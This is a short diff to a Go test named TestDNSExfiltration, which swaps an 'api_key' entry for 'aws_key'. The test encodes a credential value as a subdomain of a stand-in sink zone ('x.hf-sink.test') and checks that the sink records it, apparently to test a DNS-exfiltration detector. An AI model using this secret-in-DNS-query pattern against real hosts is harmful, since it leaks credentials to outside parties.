@@ -33,7 +33,7 @@ func TestDNSExfiltration(t *testing.T) {
 	if _, err := r.LookupHost(ctx, name); err == nil {
 		t.Fatal("expected NXDOMAIN")
 	}
-	if _, err := r.LookupHost(ctx, c["api_key"]+".x.hf-sink.test"); err == nil {
+	if _, err := r.LookupHost(ctx, c["aws_key"]+".x.hf-sink.test"); err == nil {
 		t.Fatal("expected NXDOMAIN")
 	}
 	_, _ = r.LookupHost(ctx, "example.com") // outside the zone: refused and not recorded
@@ -44,7 +44,7 @@ func TestDNSExfiltration(t *testing.T) {
 			t.Fatal("recorded a query outside the zone")
 		}
 	}
-	if !slices.Contains(found, "db_url") || !slices.Contains(found, "api_key") {
+	if !slices.Contains(found, "db_url") || !slices.Contains(found, "aws_key") {
 		t.Fatalf("hits %+v", s.Hits())
 	}
 }
